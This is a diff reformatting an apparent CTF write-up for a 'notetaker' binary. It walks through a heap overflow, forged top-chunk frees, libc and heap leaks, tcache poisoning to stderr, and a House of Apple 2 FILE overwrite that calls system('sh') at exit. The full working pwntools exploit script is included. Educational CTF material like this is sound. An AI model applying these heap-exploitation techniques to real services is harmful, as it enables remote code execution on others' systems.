@@ -41,31 +41,29 @@ code. All I need is one free, one libc leak and one heap leak.
 
 Both `create_note` and `edit_note` end with the same two instructions:
 
-<div class="code">
-  <div class="code-cap">create_note / edit_note — the read length</div>
-<pre><code><span class="k">mov</span>  eax, [rbp-<span class="n">0xc</span>]     <span class="c">; sizes[idx], the *requested* size</span>
-<span class="k">add</span>  eax, <span class="n">0x10</span>          <span class="c">; + 0x10</span>
-<span class="k">movsxd</span> rdx, eax
-<span class="k">mov</span>  rsi, [rbp-<span class="n">0x8</span>]     <span class="c">; notes[idx]</span>
-<span class="k">mov</span>  edi, <span class="n">0x0</span>
-<span class="k">call</span> read</code></pre>
-</div>
+```asm title="create_note / edit_note — the read length"
+mov  eax, [rbp-0xc]     ; sizes[idx], the *requested* size
+add  eax, 0x10          ; + 0x10
+movsxd rdx, eax
+mov  rsi, [rbp-0x8]     ; notes[idx]
+mov  edi, 0x0
+call read
+```
 
 Rebuilt, that is:
 
-<div class="code">
-  <div class="code-cap">notetaker.c, reconstructed</div>
-<pre><code><span class="k">void</span> create_note(<span class="k">void</span>) {
-    <span class="k">int</span> idx = get_int();
-    <span class="k">if</span> (idx &lt; <span class="n">0</span> || idx &gt; <span class="n">19</span>) <span class="k">return</span>;
-    <span class="k">int</span> size = get_int();
-    <span class="k">char</span> *buf = malloc(size);
-    <span class="k">if</span> (!buf) <span class="k">return</span>;
+```c title="notetaker.c, reconstructed"
+void create_note(void) {
+    int idx = get_int();
+    if (idx < 0 || idx > 19) return;
+    int size = get_int();
+    char *buf = malloc(size);
+    if (!buf) return;
     notes[idx] = buf;
     sizes[idx] = size;
-    read(<span class="n">0</span>, buf, size + <span class="n">0x10</span>);   <span class="c">// size, plus room for a terminator</span>
-}</code></pre>
-</div>
+    read(0, buf, size + 0x10);   // size, plus room for a terminator
+}
+```
 
 The `+ 0x10` is not a bounds error in the usual "one byte past the end" sense.
 `read` takes a *count*, so it writes up to `size + 0x10` bytes, and `sizes[idx]`
@@ -126,21 +124,19 @@ The low bit in `0xd51`/`0x301` is `PREV_INUSE`; clearing it trips an assert.
 
 ## Forging the top chunk
 
-<div class="code">
-  <div class="code-cap">xploit.py — first forge</div>
-<pre><code>create(<span class="n">0</span>, <span class="n">0x18</span>, b<span class="s">'chunk0'</span>)
-edit(<span class="n">0</span>, b<span class="s">'A'</span>*<span class="n">0x18</span> + p64(<span class="n">0xd51</span>))</code></pre>
-</div>
+```python title="xploit.py — first forge"
+create(0, 0x18, b'chunk0')
+edit(0, b'A'*0x18 + p64(0xd51))
+```
 
 `create(0)` gives the first chunk. Its neighbour is the top, whose header sits at
 `heap_base + 0x2b0`; `edit(0, …)` writes `0x18` bytes of fill (the last eight
 become the top's `prev_size`, which is never read) and then `0xd51` over the top's
 `size`. The heap now claims to end 0xd50 bytes after that header.
 
-<div class="code">
-  <div class="code-cap">xploit.py — force the free</div>
-<pre><code>create(<span class="n">1</span>, <span class="n">0x1000</span>, b<span class="s">'chunk1'</span>)</code></pre>
-</div>
+```python title="xploit.py — force the free"
+create(1, 0x1000, b'chunk1')
+```
 
 A `0x1010` request cannot be served from a 0xd50 top, so `sysmalloc` extends the
 brk and frees the old top as a `0xd30` chunk in the unsorted bin, with
@@ -157,13 +153,12 @@ largebin on the way through. Sorting writes bin pointers into the chunk.
 `create(2, 0x500)` then splits that chunk and returns the front of it — with the
 bin pointers still in its user data:
 
-<div class="code">
-  <div class="code-cap">xploit.py — libc leak</div>
-<pre><code>edit(<span class="n">2</span>, b<span class="s">'B'</span>*<span class="n">8</span>)
-read_note(<span class="n">2</span>)
-leak = u64(io.recvline().strip()[-<span class="n">6</span>:].ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>))
-libc.address = leak - <span class="n">0x204120</span></code></pre>
-</div>
+```python title="xploit.py — libc leak"
+edit(2, b'B'*8)
+read_note(2)
+leak = u64(io.recvline().strip()[-6:].ljust(8, b'\x00'))
+libc.address = leak - 0x204120
+```
 
 The stale `bk` is `main_arena + 0x660` = `libc + 0x204120`, which is the largebin
 head for this size. `read_note` uses `puts`, so it prints the eight `B`s I wrote
@@ -185,13 +180,12 @@ Safe-linking needs the heap base, and the same chunk still holds its own header
 in `fd_nextsize` (a largebin chunk that is the only one of its size points at
 itself). Printing one qword further:
 
-<div class="code">
-  <div class="code-cap">xploit.py — heap leak</div>
-<pre><code>edit(<span class="n">2</span>, b<span class="s">'B'</span>*<span class="n">0x10</span>)
-read_note(<span class="n">2</span>)
-heap_leak = u64(io.recvline().strip()[-<span class="n">6</span>:].ljust(<span class="n">8</span>, b<span class="s">'\x00'</span>))
-heap_base = heap_leak - <span class="n">0x2b0</span></code></pre>
-</div>
+```python title="xploit.py — heap leak"
+edit(2, b'B'*0x10)
+read_note(2)
+heap_leak = u64(io.recvline().strip()[-6:].ljust(8, b'\x00'))
+heap_base = heap_leak - 0x2b0
+```
 
 This chunk was carved from the original top, whose header is at `heap_base +
 0x2b0`. Both leaks come out of one chunk in one connection, which is why the
@@ -203,25 +197,23 @@ The first free was large, which is what produced the leak. Now I want a chunk
 small enough for tcache, because tcache is the one bin I can poison without
 another free.
 
-<div class="code">
-  <div class="code-cap">xploit.py — forge and free twice</div>
-<pre><code>edit(<span class="n">1</span>, b<span class="s">'C'</span>*<span class="n">0x1ce8</span> + p64(<span class="n">0x301</span>))   <span class="c"># top after the 0x1ce8 note -&gt; 0x300</span>
-create(<span class="n">3</span>, <span class="n">0x1cf8</span>, b<span class="s">'chunk3'</span>)        <span class="c"># too big -&gt; free -&gt; tcache[0x2c], +0x23d10</span>
-edit(<span class="n">3</span>, b<span class="s">'D'</span>*<span class="n">0x1cf8</span> + p64(<span class="n">0x301</span>))   <span class="c"># next top -&gt; 0x300</span>
-create(<span class="n">4</span>, <span class="n">0x2000</span>, b<span class="s">'chunk4'</span>)        <span class="c"># free -&gt; second entry, +0x44d10</span></code></pre>
-</div>
+```python title="xploit.py — forge and free twice"
+edit(1, b'C'*0x1ce8 + p64(0x301))   # top after the 0x1ce8 note -> 0x300
+create(3, 0x1cf8, b'chunk3')        # too big -> free -> tcache[0x2c], +0x23d10
+edit(3, b'D'*0x1cf8 + p64(0x301))   # next top -> 0x300
+create(4, 0x2000, b'chunk4')        # free -> second entry, +0x44d10
+```
 
 Each round frees a different forged top, so tcache's double-free check
 (`e->key == tcache`) never fires even though the bin receives the same size
 twice.
 
-<div class="code">
-  <div class="code-cap">heap layout</div>
-<pre><code>heap_base + <span class="n">0x290</span>   note <span class="n">0</span> chunk
-heap_base + <span class="n">0x2b0</span>   first top (freed by the first forge)
-heap_base + <span class="n">0x23d00</span> second top -&gt; tcache[<span class="n">0x2c</span>], entry +<span class="n">0x23d10</span>
-heap_base + <span class="n">0x44d00</span> third top  -&gt; tcache[<span class="n">0x2c</span>], entry +<span class="n">0x44d10</span></code></pre>
-</div>
+```text title="heap layout"
+heap_base + 0x290   note 0 chunk
+heap_base + 0x2b0   first top (freed by the first forge)
+heap_base + 0x23d00 second top -> tcache[0x2c], entry +0x23d10
+heap_base + 0x44d00 third top  -> tcache[0x2c], entry +0x44d10
+```
 
 tcache index for `0x2e0` is `(0x2e0 - 0x20) / 0x10 = 0x2c`, and the chain is
 LIFO: `0x44d10 -> 0x23d10 -> 0`. `0x2e0` is under `tcache_max` (0x410), which is
@@ -234,11 +226,10 @@ glibc 2.39 stores the tcache `next` as `(chunk_addr >> 12) ^ target`, where
 chunk. The heap leak gave me the base, so the mask is known and any target is
 reachable.
 
-<div class="code">
-  <div class="code-cap">xploit.py — poison</div>
-<pre><code>mangle_target = mangle(heap_base+<span class="n">0x44d00</span>+<span class="n">0x10</span>, libc.sym[<span class="s">'_IO_2_1_stderr_'</span>])
-edit(<span class="n">3</span>, b<span class="s">'C'</span>*<span class="n">0x1cf8</span> + p64(<span class="n">0x2e1</span>) + p64(mangle_target))</code></pre>
-</div>
+```python title="xploit.py — poison"
+mangle_target = mangle(heap_base+0x44d00+0x10, libc.sym['_IO_2_1_stderr_'])
+edit(3, b'C'*0x1cf8 + p64(0x2e1) + p64(mangle_target))
+```
 
 `edit(3, …)` starts at the `0x1cf8` note. After `0x1cf8` bytes it lands on the
 forged top's `size` at `+0x44d08`; the next qword is the tcache `next` field at
@@ -251,11 +242,10 @@ which is that address.
 
 ## `malloc` returns `stderr`
 
-<div class="code">
-  <div class="code-cap">xploit.py — pop the poisoned entry</div>
-<pre><code>create(<span class="n">5</span>, <span class="n">0x2d8</span>, b<span class="s">'chunk5'</span>)   <span class="c"># pops heap+0x44d10</span>
-create(<span class="n">6</span>, <span class="n">0x2d8</span>, b<span class="s">'chunk6'</span>)   <span class="c"># pops _IO_2_1_stderr_</span></code></pre>
-</div>
+```python title="xploit.py — pop the poisoned entry"
+create(5, 0x2d8, b'chunk5')   # pops heap+0x44d10
+create(6, 0x2d8, b'chunk6')   # pops _IO_2_1_stderr_
+```
 
 `0x2d8` is not magic: it is the largest request that still rounds to `0x2e0`, so
 both allocations come from the bin I poisoned. The program stores `stderr` in
@@ -288,11 +278,10 @@ vtable for the first call and an attacker-controlled wide vtable for the second.
 </table>
 </div>
 
-<div class="code">
-  <div class="code-cap">xploit.py — build the FILE</div>
-<pre><code>file = IO_FILE_plus_struct().house_of_apple2_execmd_when_exit(
-    libc.sym[<span class="s">'_IO_2_1_stderr_'</span>], libc.sym[<span class="s">'_IO_wfile_jumps'</span>], libc.sym.system, <span class="s">"sh"</span>)</code></pre>
-</div>
+```python title="xploit.py — build the FILE"
+file = IO_FILE_plus_struct().house_of_apple2_execmd_when_exit(
+    libc.sym['_IO_2_1_stderr_'], libc.sym['_IO_wfile_jumps'], libc.sym.system, "sh")
+```
 
 Two aliases do the work, and they are worth spelling out:
 
@@ -311,16 +300,15 @@ Two aliases do the work, and they are worth spelling out:
 
 No stack pivot, no second bug. The program exits normally and glibc flushes:
 
-<div class="code">
-  <div class="code-cap">trigger chain</div>
-<pre><code>exit
+```text title="trigger chain"
+exit
  └─ __run_exit_handlers
      └─ _IO_cleanup
          └─ _IO_flush_all
-             └─ _IO_OVERFLOW(stderr, EOF)        = [vtable+<span class="n">0x18</span>] = _IO_wfile_overflow
+             └─ _IO_OVERFLOW(stderr, EOF)        = [vtable+0x18] = _IO_wfile_overflow
                  └─ _IO_wdoallocbuf(stderr)
-                     └─ [stderr+<span class="n">0x68</span>](stderr)    = system(<span class="s">"  sh"</span>)</code></pre>
-</div>
+                     └─ [stderr+0x68](stderr)    = system("  sh")
+```
 
 With `_mode = 0`, `_IO_write_base = 0` and `_IO_write_ptr = 1`, `_IO_flush_all`
 sees pending output on a non-wide file and calls the overflow slot.
@@ -339,105 +327,104 @@ do has already run.
 The full script, same as `xploit.py`. `GDB=1` opens it under pwndbg,
 `REMOTE=1 ./xploit.py <host> <port>` points it at the service.
 
-<div class="code">
-  <div class="code-cap">xploit.py</div>
-<pre><code><span class="k">from</span> pwn <span class="k">import</span> *
-<span class="k">from</span> pwncli <span class="k">import</span> IO_FILE_plus_struct
+```python title="xploit.py"
+from pwn import *
+from pwncli import IO_FILE_plus_struct
 
 
-<span class="k">def</span> start(argv=[], *a, **kw):
-    <span class="k">if</span> args.GDB:
-        <span class="k">return</span> gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
-    <span class="k">elif</span> args.REMOTE:
-        <span class="k">return</span> remote(sys.argv[<span class="n">1</span>], sys.argv[<span class="n">2</span>], *a, **kw)
-    <span class="k">else</span>:
-        <span class="k">return</span> process([exe] + argv, *a, **kw)
+def start(argv=[], *a, **kw):
+    if args.GDB:
+        return gdb.debug([exe] + argv, gdbscript=gdbscript, *a, **kw)
+    elif args.REMOTE:
+        return remote(sys.argv[1], sys.argv[2], *a, **kw)
+    else:
+        return process([exe] + argv, *a, **kw)
 
-gdbscript = <span class="s">'''
+gdbscript = '''
 init-pwndbg
 set follow-fork-mode parent
 set follow-exec-mode same
 continue
-'''</span>.format(**locals())
+'''.format(**locals())
 
-exe = <span class="s">'./notetaker_patched'</span>
-elf = context.binary = ELF(exe, checksec=<span class="k">False</span>)
-context.terminal = [<span class="s">'tmux'</span>, <span class="s">'splitw'</span>, <span class="s">'-h'</span>]
-context.log_level = <span class="s">'info'</span>
+exe = './notetaker_patched'
+elf = context.binary = ELF(exe, checksec=False)
+context.terminal = ['tmux', 'splitw', '-h']
+context.log_level = 'info'
 
-<span class="k">def</span> logleak(name, val):  log.success(name+<span class="s">' = %#x'</span> % val)
-<span class="k">def</span> loglibc(): log.success(<span class="s">'libc addr = %#x'</span> % libc.address)
-<span class="k">def</span> logbase(): log.success(<span class="s">'pie addr = %#x'</span> % elf.address)
-<span class="k">def</span> sa(delim,data): <span class="k">return</span> io.sendafter(delim,data)
-<span class="k">def</span> sla(delim,line): <span class="k">return</span> io.sendlineafter(delim,line)
-<span class="k">def</span> sl(line): <span class="k">return</span> io.sendline(line)
-<span class="k">def</span> mangle(heap_base, ptr):<span class="k">return</span> (heap_base &gt;&gt; <span class="n">12</span>) ^ ptr
-<span class="k">def</span> demangle(mangled_ptr, heap_base):<span class="k">return</span> (heap_base &gt;&gt; <span class="n">12</span>) ^ mangled_ptr
+def logleak(name, val):  log.success(name+' = %#x' % val)
+def loglibc(): log.success('libc addr = %#x' % libc.address)
+def logbase(): log.success('pie addr = %#x' % elf.address)
+def sa(delim,data): return io.sendafter(delim,data)
+def sla(delim,line): return io.sendlineafter(delim,line)
+def sl(line): return io.sendline(line)
+def mangle(heap_base, ptr):return (heap_base >> 12) ^ ptr
+def demangle(mangled_ptr, heap_base):return (heap_base >> 12) ^ mangled_ptr
 
-<span class="c"># ===========================================================</span>
-<span class="c">#                    EXPLOIT GOES HERE</span>
-<span class="c"># ===========================================================</span>
+# ===========================================================
+#                    EXPLOIT GOES HERE
+# ===========================================================
 
-<span class="c"># Lib-C library</span>
-libc = ELF(<span class="s">"./libc/libc.so.6"</span>)
-ld = ELF(<span class="s">"./libc/ld-linux-x86-64.so.2"</span>)
+# Lib-C library
+libc = ELF("./libc/libc.so.6")
+ld = ELF("./libc/ld-linux-x86-64.so.2")
 
-<span class="c"># Helper functions</span>
-<span class="k">def</span> create(idx, size, data):
-    sla(b<span class="s">'&gt;&gt; '</span>, b<span class="s">'1'</span>)
-    sla(b<span class="s">'&gt;&gt; '</span>, str(idx).encode())
-    sla(b<span class="s">'&gt;&gt; '</span>, str(size).encode())
-    sa(b<span class="s">'&gt;&gt; '</span>, data)
+# Helper functions
+def create(idx, size, data):
+    sla(b'>> ', b'1')
+    sla(b'>> ', str(idx).encode())
+    sla(b'>> ', str(size).encode())
+    sa(b'>> ', data)
 
-<span class="k">def</span> read_note(idx):
-    sla(b<span class="s">'&gt;&gt; '</span>, b<span class="s">'2'</span>)
-    sla(b<span class="s">'&gt;&gt; '</span>, str(idx).encode())
+def read_note(idx):
+    sla(b'>> ', b'2')
+    sla(b'>> ', str(idx).encode())
 
-<span class="k">def</span> edit(idx, data):
-    sla(b<span class="s">'&gt;&gt; '</span>, b<span class="s">'3'</span>)
-    sla(b<span class="s">'&gt;&gt; '</span>, str(idx).encode())
-    sa(b<span class="s">'&gt;&gt; '</span>, data)
+def edit(idx, data):
+    sla(b'>> ', b'3')
+    sla(b'>> ', str(idx).encode())
+    sa(b'>> ', data)
 
 io = start()
 
-create(<span class="n">0</span>,<span class="n">0x18</span>,b<span class="s">'chunk0'</span>)
-edit(<span class="n">0</span>,b<span class="s">'A'</span>*<span class="n">0x18</span> + p64(<span class="n">0xd51</span>))
-create(<span class="n">1</span>,<span class="n">0x1000</span>,b<span class="s">'chunk1'</span>)
-create(<span class="n">1</span>,<span class="n">0x1ce8</span>,b<span class="s">'chunk1sec'</span>)
-create(<span class="n">2</span>,<span class="n">0x500</span>,b<span class="s">'chunk2'</span>)
+create(0,0x18,b'chunk0')
+edit(0,b'A'*0x18 + p64(0xd51))
+create(1,0x1000,b'chunk1')
+create(1,0x1ce8,b'chunk1sec')
+create(2,0x500,b'chunk2')
 
-edit(<span class="n">2</span>,b<span class="s">'B'</span>*<span class="n">8</span>)
-read_note(<span class="n">2</span>)
-leak = u64(io.recvline().strip()[-<span class="n">6</span>:].ljust(<span class="n">8</span>,b<span class="s">'\x00'</span>))
-libc.address = leak - <span class="n">0x204120</span>
-logleak(<span class="s">'leak'</span>,leak)
+edit(2,b'B'*8)
+read_note(2)
+leak = u64(io.recvline().strip()[-6:].ljust(8,b'\x00'))
+libc.address = leak - 0x204120
+logleak('leak',leak)
 loglibc()
-<span class="c">#</span>
-edit(<span class="n">2</span>,b<span class="s">'B'</span>*<span class="n">0x10</span>)
-read_note(<span class="n">2</span>)
-heap_leak = u64(io.recvline().strip()[-<span class="n">6</span>:].ljust(<span class="n">8</span>,b<span class="s">'\x00'</span>)) 
-heap_base = heap_leak - <span class="n">0x2b0</span>
-logleak(<span class="s">'heap leak'</span>,heap_leak)
-logleak(<span class="s">'heap base'</span>,heap_base)
-<span class="c">#</span>
-edit(<span class="n">1</span>,b<span class="s">'C'</span>*<span class="n">0x1ce8</span> + p64(<span class="n">0x301</span>))
-create(<span class="n">3</span>,<span class="n">0x1cf8</span>,b<span class="s">'chunk3'</span>)
-edit(<span class="n">3</span>,b<span class="s">'D'</span>*<span class="n">0x1cf8</span> + p64(<span class="n">0x301</span>))
-create(<span class="n">4</span>,<span class="n">0x2000</span>,b<span class="s">'chunk4'</span>)
-<span class="c">#</span>
-file = IO_FILE_plus_struct().house_of_apple2_execmd_when_exit(libc.sym[<span class="s">'_IO_2_1_stderr_'</span>], libc.sym._IO_wfile_jumps, libc.sym.system, <span class="s">"sh"</span>)
+#
+edit(2,b'B'*0x10)
+read_note(2)
+heap_leak = u64(io.recvline().strip()[-6:].ljust(8,b'\x00')) 
+heap_base = heap_leak - 0x2b0
+logleak('heap leak',heap_leak)
+logleak('heap base',heap_base)
+#
+edit(1,b'C'*0x1ce8 + p64(0x301))
+create(3,0x1cf8,b'chunk3')
+edit(3,b'D'*0x1cf8 + p64(0x301))
+create(4,0x2000,b'chunk4')
+#
+file = IO_FILE_plus_struct().house_of_apple2_execmd_when_exit(libc.sym['_IO_2_1_stderr_'], libc.sym._IO_wfile_jumps, libc.sym.system, "sh")
 print(file)
-<span class="c">#</span>
-mangle_target = mangle(heap_base+<span class="n">0x44d00</span>+<span class="n">0x10</span>,libc.sym[<span class="s">'_IO_2_1_stderr_'</span>])
-edit(<span class="n">3</span>,b<span class="s">'C'</span>*<span class="n">0x1cf8</span> + p64(<span class="n">0x2e1</span>) + p64(mangle_target))
-create(<span class="n">5</span>,<span class="n">0x2d8</span>,b<span class="s">'chunk5'</span>)
-create(<span class="n">6</span>,<span class="n">0x2d8</span>,b<span class="s">'chunk6'</span>)
-edit(<span class="n">6</span>,file)
-sl(b<span class="s">'4'</span>)
+#
+mangle_target = mangle(heap_base+0x44d00+0x10,libc.sym['_IO_2_1_stderr_'])
+edit(3,b'C'*0x1cf8 + p64(0x2e1) + p64(mangle_target))
+create(5,0x2d8,b'chunk5')
+create(6,0x2d8,b'chunk6')
+edit(6,file)
+sl(b'4')
 
 
-io.interactive()</code></pre>
-</div>
+io.interactive()
+```
 
 It targets `./notetaker_patched`, which is not a fixed build: the code sections
 and Build ID are byte-identical to `notetaker`. It only swaps `PT_INTERP` and
